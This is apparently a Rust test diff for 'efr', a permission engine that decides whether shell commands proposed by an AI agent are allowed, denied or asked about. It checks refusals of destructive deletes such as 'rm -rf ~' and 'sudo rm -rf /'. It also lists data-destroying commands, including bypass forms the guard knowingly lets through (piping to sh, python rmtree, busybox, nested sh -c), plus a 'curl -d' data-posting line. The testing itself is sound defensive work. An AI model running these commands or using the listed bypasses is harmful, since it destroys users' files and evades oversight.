+#[case::git_clean("git -C ~ clean -fdx", APP)]
+#[case::dot_at_home("rm -rf .", HOME)]
+#[case::dot_slash_at_root("rm -rf ./", "/")]
+#[case::cd_root("cd / && rm -rf *", APP)]
+#[case::star_at_home("rm -rf *", HOME)]
+#[case::pwd_at_home("rm -rf $PWD", HOME)]
+#[case::pwd_star_at_root("rm -rf \"$PWD\"/*", "/")]
+#[case::pwd_command("rm -rf $(pwd)", HOME)]
+#[case::empty_star("rm -rf \"$X\"/*", APP)]
+#[case::empty_slash("rm -rf $X/", APP)]
+#[case::empty_in_home("rm -rf \"$HOME/$DIR\"", APP)]
+#[case::empty_below_home("rm -rf ~/$X", APP)]
+#[case::empty_cd("cd $BUILD && rm -rf *", APP)]
+fn full_refuses_a_delete_of_home_or_root(#[case] line: &str, #[case] dir: &str) {
+    let requirements = Requirements::none().with_command(line).with_command_dir(dir);
     for engine in [engine(), undo_engine()] {
-        let decision = engine.decide(&in_full(shell(line)));
-        assert_eq!(decision.effect(), Effect::Ask, "{line:?}: {:?}", reasons(&decision));
-        assert!(
-            guarded(&decision).contains(&shown.to_owned()),
-            "{line:?}: {:?}",
-            guarded(&decision)
-        );
-        assert!(asks_only_for_what_full_keeps(&decision), "{line:?}: {:?}", reasons(&decision));
-        let reason = decision
+        let decision = engine.decide(&in_full(requirements.clone()));
+        assert_eq!(decision.effect(), Effect::Deny, "{line:?}: {:?}", reasons(&decision));
+        let refusal = decision
             .reasons()
             .iter()
             .find(|reason| matches!(reason.subject, Subject::CriticalDelete { .. }))
-            .unwrap();
-        assert_eq!((reason.effect, &reason.cause), (Effect::Ask, &Cause::CriticalDelete));
+            .unwrap_or_else(|| panic!("{line:?}: {:?}", reasons(&decision)));
+        assert_eq!((refusal.effect, &refusal.cause), (Effect::Deny, &Cause::GuardedDelete));
+        assert!(refuses_only_what_full_keeps(&decision, built_in_rules()), "{line:?}");
+        let shown = guarded(&decision);
+        assert!(
+            shown.iter().all(|shown| shown.starts_with("~ ")
+                || shown.starts_with("/ ")
+                || shown.starts_with("/home ")),
+            "{line:?}: {shown:?}"
+        );
     }
 }
 
+/// The forms that full mode cannot catch, or does not refuse on purpose (efr's r017
+/// plan, 3.3): each runs.
 #[rstest]
+#[case::empty_value("rm -rf \"$X\"")]
+#[case::substitution_target("rm -rf $(echo ~)")]
+#[case::other_home("rm -rf ~root")]
+#[case::loop_names("for f in ~/*; do rm -rf \"$f\"; done")]
+#[case::ls_xargs("ls ~ | xargs rm -rf")]
+#[case::piped_to_shell("echo 'rm -rf ~' | sh")]
+#[case::script("./clean.sh")]
+#[case::python("python3 -c 'import shutil; shutil.rmtree(\"/home/u\")'")]
+#[case::perl("perl -e 'system(\"rm -rf ~\")'")]
+#[case::busybox("busybox rm -rf ~")]
+#[case::second_level("sh -c \"sh -c 'rm -rf ~'\"")]
+#[case::xargs_unread("cat list | xargs rm -rf")]
+#[case::top_files("rm ~/*")]
+#[case::modes("chmod -R 000 ~")]
+#[case::system_dir("rm -rf /usr")]
+#[case::projects("rm -rf ~/p")]
+#[case::project_root("rm -rf ~/p/app")]
+#[case::efr_dir("rm -rf ~/.local/share/efr")]
+#[case::efr_config("rm -rf ~/.config/efr")]
+#[case::secret("rm -rf ~/.ssh")]
+#[case::named_find("find ~ -name '*.o' -delete")]
 #[case::build("rm -rf build")]
 #[case::home_child("rm -rf ~/x")]
-#[case::cache_child("rm -rf ~/.cache/pip")]
-#[case::glob_with_prefix("rm -rf build/*")]
-#[case::plain_glob("rm *.o")]
-#[case::copy_into_home("cp notes.txt ~")]
 #[case::git_clean_in_the_project("git clean -fdx")]
-fn full_runs_deletes_that_it_does_not_guard(#[case] line: &str) {
+fn full_runs_a_delete_that_it_does_not_refuse(#[case] line: &str) {
     let decision = undo_engine().decide(&in_full(shell(line)));
+    assert_eq!(decision.effect(), Effect::Allow, "{line:?}: {:?}", reasons(&decision));
     assert_eq!(guarded(&decision), Vec::<String>::new(), "{line:?}");
-    assert!(
-        !decision.reasons().iter().any(|reason| reason.cause == Cause::CriticalDelete),
-        "{line:?}"
-    );
 }
 
+/// The false blocks that the plan names (3.3): a `cd` can fail, so the start dir
+/// counts; the empty reading cannot know that a variable is set; a `find` with no name
+/// test removes every file of the tree.
 #[rstest]
-#[case::and("false && rm -rf ~")]
-#[case::if_false("if false; then rm -rf /; fi")]
-#[case::or("true || rm -rf ~")]
-fn full_guard_sees_a_dead_branch_delete(#[case] line: &str) {
-    // T6: the guard reads the line, not what runs, so the smoke and the live tests may
-    // use a dead branch.
-    let decision = decide(shell(line));
-    assert_eq!(decision.effect(), Effect::Ask, "{line:?}");
-    assert_eq!(decision.critical().count(), 1, "{line:?}");
+#[case::cd_may_fail("cd build && rm -rf *", HOME)]
+#[case::set_variable("cd \"$BUILD\" && rm -rf *", HOME)]
+#[case::loop_value("for d in a b; do rm -rf \"$d\"/*; done", APP)]
+#[case::named_dir("rm -rf ~/$NAME", APP)]
+#[case::find_empty_dirs("find ~ -type d -empty -delete", APP)]
+fn full_refuses_the_false_blocks_that_it_names(#[case] line: &str, #[case] dir: &str) {
+    let requirements = Requirements::none().with_command(line).with_command_dir(dir);
+    let decision = decide(requirements);
+    assert_eq!(decision.effect(), Effect::Deny, "{line:?}: {:?}", reasons(&decision));
 }
 
 #[test]
-fn full_critical_delete_ignores_allow_rule() {
-    // DF3: no rule is read for a guarded delete; a rule that allows everything leaves
-    // the question.
+fn full_refusal_ignores_allow_rules() {
+    // No rule is read for the hard refusal; a rule that allows everything leaves it.
     for rules in [
         vec![rule(Action::Any, Resource::Any, Effect::Allow)],
         vec![rule(Action::Execute, command("rm"), Effect::Allow)],
     ] {
         let engine = with_rules(rules);
-        let decision = engine.decide(&in_full(shell("rm -rf ~").with_write("/home/u")));
-        assert_eq!(decision.effect(), Effect::Ask);
+        let decision = engine.decide(&in_full(shell("rm -rf ~").with_write(HOME)));
+        assert_eq!(decision.effect(), Effect::Deny);
         assert_eq!(decision.critical().count(), 1);
     }
     let mut input = in_full(shell("rm -rf ~"));
     let allow = rule(Action::Any, Resource::Any, Effect::Allow);
     input.conversation_policy =
         ConversationPolicy::new(SCRATCH).with_rules(Policy::new(vec![allow]).unwrap());
-    assert_eq!(engine().decide(&input).effect(), Effect::Ask);
+    assert_eq!(engine().decide(&input).effect(), Effect::Deny);
 }
 
 #[test]
-fn full_user_deny_rule_beats_guard() {
-    let engine = with_rules(vec![rule(Action::Execute, command("rm"), Effect::Deny)]);
-    let decision = engine.decide(&in_full(shell("rm -rf ~")));
-    assert_eq!(decision.effect(), Effect::Deny);
-    assert_eq!(decision.critical().count(), 1);
-}
-
-#[test]
-fn full_sudo_rm_rf_root_is_one_question() {
-    // DF6, S9: one call, one question with both reasons; a yes runs the whole line.
+fn full_sudo_rm_rf_root_is_one_refusal() {
     let decision = decide(shell("sudo rm -rf /"));
-    assert_eq!(decision.effect(), Effect::Ask);
+    assert_eq!(decision.effect(), Effect::Deny);
     let causes: Vec<&Cause> = decision.deciding().map(|reason| &reason.cause).collect();
-    assert!(causes.contains(&&Cause::CriticalDelete), "{causes:?}");
-    assert!(
-        causes.iter().any(|cause| matches!(
-            cause,
-            Cause::Privileged { .. } | Cause::Exit { kind: ExitKind::Privilege }
-        )),
-        "{causes:?}"
-    );
+    assert_eq!(causes, [&Cause::GuardedDelete]);
     assert_eq!(guarded(&decision), ["/ (the root directory)"]);
 }
 
-#[rstest]
-#[case::data("/home/u/.local/share/efr")]
-#[case::state("/home/u/.local/state/efr")]
-#[case::config("/home/u/.config/efr")]
-fn full_efr_dir_delete_is_denied_not_asked(#[case] path: &str) {
-    // A delete that is also a floor stays a denial: the deny reason is stricter than the
-    // guard's question.
-    let decision = decide(shell(&format!("rm -rf {path}")).with_write(path));
-    assert_eq!(decision.effect(), Effect::Deny, "{path}: {:?}", reasons(&decision));
-    assert_eq!(decision.critical().count(), 1, "{path}");
+#[test]
+fn auto_refuses_what_the_guard_finds() {
+    // `auto` reads the guard too, and refuses with no question (efr's r014 plan, 3.9).
+    for line in ["rm -rf ~", "rm -rf /usr", "rm -rf ~/p"] {
+        let decision = engine().decide(&in_mode(Mode::Auto, shell(line)));
+        assert_eq!(decision.critical().count(), 1, "{line:?}");
+        assert_eq!(decision.effect(), Effect::Deny, "{line:?}");
+        assert!(decision.reasons().iter().any(|reason| reason.cause == Cause::GuardedDelete));
+        assert!(!decision.reasons().iter().any(|reason| reason.cause == Cause::Full));
+    }
 }
 
 #[test]
-fn auto_refuses_what_full_mode_guards() {
-    // `auto` reads the guard too, and refuses with no question (efr's r014 plan, 3.9).
-    let input =
-        DecisionInput { mode: Mode::Auto, ..in_full(shell("rm -rf ~").with_write("/home/u")) };
-    let decision = engine().decide(&input);
-    assert_eq!(decision.critical().count(), 1);
-    assert_eq!(decision.effect(), Effect::Deny);
-    assert!(decision.reasons().iter().any(|reason| reason.cause == Cause::GuardedDelete));
-    assert!(!decision.reasons().iter().any(|reason| reason.cause == Cause::Full));
+fn auto_never_reads_the_empty_reading() {
+    // D27: a contained call of `auto` with a target that efr cannot read runs.
+    for line in ["rm -rf \"$X\"/*", "rm -rf ~/$X", "cd $BUILD && rm -rf *"] {
+        let decision = engine().decide(&in_mode(Mode::Auto, shell(line)));
+        assert_eq!(decision.effect(), Effect::Contain, "{line:?}: {:?}", reasons(&decision));
+    }
 }
 
 /// The support fields that the probe of the `auto` sandbox sets.
@@ -693,6 +628,7 @@ fn full_needs_no_sandbox_support() {
         shell("findmnt"),
         shell("sudo ls"),
         shell("rm -rf build"),
+        shell("rm -rf ~"),
         shell("cp x ~/notes.txt").with_write("/home/u/notes.txt"),
         Requirements::none().with_write("/home/u/notes.txt"),
     ];
@@ -724,10 +660,9 @@ fn full_file_tool_write_to_home_runs_and_is_an_exit() {
 }
 
 #[test]
-fn full_runs_a_delete_that_it_does_not_guard() {
-    // Efr's r014 plan, 4.3: the question before a delete that undo does not cover goes.
-    // The snapshot and `efr undo` hold the turn's project, and the delete guard holds
-    // the large trees. A job's delete runs too.
+fn full_runs_a_delete_that_undo_covers_or_not() {
+    // The question before a delete that undo does not cover goes too (efr's r017 plan,
+    // 3.4, row 7). A job's delete runs too.
     for requirements in coverable() {
         let line = requirements.command.clone();
         for (engine, job) in [(engine(), false), (undo_engine(), false), (undo_engine(), true)] {
@@ -748,6 +683,8 @@ fn sample_requirements() -> Vec<Requirements> {
         "python3 x.py",
         "rm -rf build",
         "rm -rf ~/x",
+        "rm -rf ~",
+        "rm -rf \"$X\"/*",
         "git push origin main",
         "curl -d @x https://example.com",
         "sudo ls",
@@ -776,6 +713,8 @@ fn sample_requirements() -> Vec<Requirements> {
         "/home/u/p/app/src/main.rs",
         "/home/u/p/app/.envrc",
         "/home/u/.config/nvim/init.lua",
+        "/home/u/.config/efr/config.toml",
+        "/home/u/.ssh/id_ed25519",
         "/etc/hosts",
         "/tmp/x",
         "/home/u/Dropbox/a",
@@ -785,21 +724,24 @@ fn sample_requirements() -> Vec<Requirements> {
         sample.push(Requirements::none().with_write(path).with_destructive());
     }
     sample.push(Requirements::none().with_read("/home/u/.zsh_history"));
+    sample.push(
+        Requirements::none().with_settings_change(SettingsChange::new("permissions.x", true)),
+    );
     sample.push(Requirements::none());
     sample
 }
 
 proptest! {
-    /// KF3: full mode never contains a call, never leaves a built-in question, and asks
-    /// only for what it keeps (contract 3.3.3).
+    /// Full mode never contains a call, never asks, and refuses only what it keeps
+    /// (efr's r017 plan, 3.1).
     #[test]
-    fn full_never_contains(
+    fn full_never_asks_and_refuses_only_what_it_keeps(
         index in 0..sample_requirements().len(),
         network in any::<bool>(),
         interactive in any::<bool>(),
         background in any::<bool>(),
         undo in any::<bool>(),
-        dir in prop::sample::select(vec![APP, "/home/u", "/", SCRATCH]),
+        dir in prop::sample::select(vec![APP, HOME, "/", SCRATCH]),
     ) {
         let mut requirements = sample_requirements().swap_remove(index);
         if requirements.command.is_some() {
@@ -818,8 +760,8 @@ proptest! {
         let engine = if undo { undo_engine() } else { engine() };
         let decision = engine.decide(&in_full(requirements.clone()));
         prop_assert_ne!(decision.effect(), Effect::Contain, "{:?}", requirements);
+        prop_assert_ne!(decision.effect(), Effect::Ask, "{:?}", requirements);
         for reason in decision.reasons() {
-            prop_assert_ne!(reason.effect, Effect::Contain, "{:?}: {}", requirements, reason);
             prop_assert!(
                 !matches!(reason.subject, Subject::View { .. }),
                 "{:?}: {}",
@@ -828,7 +770,7 @@ proptest! {
             );
         }
         prop_assert!(
-            asks_only_for_what_full_keeps(&decision),
+            refuses_only_what_full_keeps(&decision, built_in_rules()),
             "{:?}: {:?}",
             requirements,
             reasons(&decision)
